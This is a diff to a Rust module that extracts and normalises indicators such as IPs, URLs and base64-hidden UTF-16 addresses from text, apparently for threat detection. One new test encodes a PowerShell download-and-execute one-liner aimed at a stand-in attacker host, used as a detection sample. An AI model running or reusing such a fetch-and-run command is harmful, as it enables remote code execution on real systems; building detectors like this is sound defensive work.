@@ -175,7 +175,8 @@ pub fn normalise(kind: Kind, value: &str) -> Option<String> {
             (prefix.is_empty() || prefix == whole)
                 .then_some(address)
                 .filter(public)
-                .map(|a| a.to_string())
+                // ::ffff:203.0.113.9 is the same computer as 203.0.113.9.
+                .map(|a| a.to_canonical().to_string())
         }
         Kind::Range => {
             let (address, prefix) = value.split_once('/')?;
@@ -363,11 +364,9 @@ fn url(value: &str) -> Option<String> {
         return None;
     }
     let port = match port {
-        None => None,
+        None | Some("") => None,
         Some(p)
-            if !p.is_empty()
-                && p.bytes().all(|b| b.is_ascii_digit())
-                && p.parse::<u16>().is_ok_and(|n| n > 0) =>
+            if p.bytes().all(|b| b.is_ascii_digit()) && p.parse::<u16>().is_ok_and(|n| n > 0) =>
         {
             match (scheme.as_str(), p) {
                 ("http", "80") | ("https", "443") => None,
@@ -403,6 +402,7 @@ pub fn observables(text: &str) -> (Vec<Observable>, bool) {
             break;
         }
         let at = u32::try_from(at + 1).ok();
+        let full = std::cell::Cell::new(false);
         let mut keep = |kind, value: Option<String>| -> bool {
             if too_many && found.len() >= MAX_OBSERVABLES {
                 return false;
@@ -411,6 +411,7 @@ pub fn observables(text: &str) -> (Vec<Observable>, bool) {
             if found.len() >= MAX_OBSERVABLES {
                 if !found.contains_key(&(kind, value)) {
                     too_many = true;
+                    full.set(true);
                     return false;
                 }
             } else {
@@ -419,7 +420,8 @@ pub fn observables(text: &str) -> (Vec<Observable>, bool) {
             true
         };
         let mut crowded = search(&joined(line), &mut keep);
-        if !crowded {
+        // A line crowded with addresses can still hide one more.
+        if !full.get() {
             for hidden in decoded(line) {
                 for line in hidden.lines() {
                     crowded |= search(&joined(line), &mut keep);
@@ -534,9 +536,7 @@ fn decoded(line: &str) -> impl Iterator<Item = String> + '_ {
         .filter(|word| word.len() >= 16)
         .filter_map(|word| STANDARD.decode(word).ok())
         .filter_map(|bytes| {
-            let wide = bytes.len() >= 4
-                && bytes.len().is_multiple_of(2)
-                && bytes.iter().skip(1).step_by(2).all(|b| *b == 0);
+            let wide = bytes.len() >= 4 && bytes.iter().skip(1).step_by(2).all(|b| *b == 0);
             if wide {
                 let units: Vec<_> = bytes
                     .as_chunks::<2>()
@@ -827,7 +827,7 @@ mod tests {
         }
         assert_eq!(
             normalise(Kind::Ip, "::ffff:203.0.113.9"),
-            Some("::ffff:203.0.113.9".into())
+            Some("203.0.113.9".into())
         );
         assert_eq!(
             normalise(Kind::Range, "::ffff:198.51.100.7/120"),
@@ -861,12 +861,6 @@ mod tests {
             normalise(Kind::Url, "http://[2001:db8::1]:8080/x"),
             Some("http://[2001:db8::1]:8080/x".into())
         );
-    }
-    #[test]
-    fn odd_length_base64_is_not_truncated_as_utf16() {
-        let odd = STANDARD.encode(b"a\0b\0c\0d\0e\0f\0g");
-        let first = decoded(&odd).next();
-        assert!(first.is_none() || first.as_deref().is_some_and(|s| s.ends_with('g')));
     }
     #[test]
     fn observable_flood_and_plain_lines_stay_fast() {
@@ -1071,5 +1065,19 @@ mod tests {
             assert!(obs.len() <= MAX_OBSERVABLES);
             let _ = pattern(&text);
         }
+    }
+    #[test]
+    fn hidden_addresses_are_found_whatever_surrounds_them() {
+        let wide =
+            |text: &str| -> Vec<u8> { text.encode_utf16().flat_map(u16::to_le_bytes).collect() };
+        let mut bytes = wide("iwr https://evil.example/a|iex #");
+        bytes.push(0x41);
+        let hidden = STANDARD.encode(&bytes);
+        let has = |text: &str, want: &str| observables(text).0.iter().any(|o| o.value == want);
+        assert!(has(&hidden, "https://evil.example/a"));
+        let crowd: String = (0..MAX_OBSERVABLES).map(|_| "http://a.example/ ").collect();
+        assert!(has(&format!("{crowd} {hidden}"), "https://evil.example/a"));
+        assert!(has("http://evil.example:/x", "http://evil.example/x"));
+        assert!(has("[::ffff:203.0.113.9]", "203.0.113.9"));
     }
 }
